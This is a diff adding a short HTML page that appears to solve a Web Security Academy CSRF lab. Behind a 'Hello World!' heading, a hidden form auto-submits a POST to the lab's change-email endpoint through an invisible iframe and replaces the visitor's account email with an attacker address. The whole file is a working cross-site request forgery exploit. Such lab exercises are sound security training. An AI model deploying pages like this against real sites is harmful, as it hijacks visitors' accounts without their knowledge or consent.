@@ -1,0 +1,10 @@
+<html>
+    <body>
+        <h1>Hello World!</h1>
+        <iframe style="display:none" name="hidden-iframe"></iframe>
+        <form action="https://0a67008903b4eed18020c14e00b00055.web-security-academy.net/my-account/change-email" method="POST" target="hidden-iframe" id="hidden-form">
+            <input type="hidden" name="email" value="h3ck3r@mail.in">
+        </form>
+        <script>document.getElementById("hidden-form").submit()</script>
+    </body>
+</html>
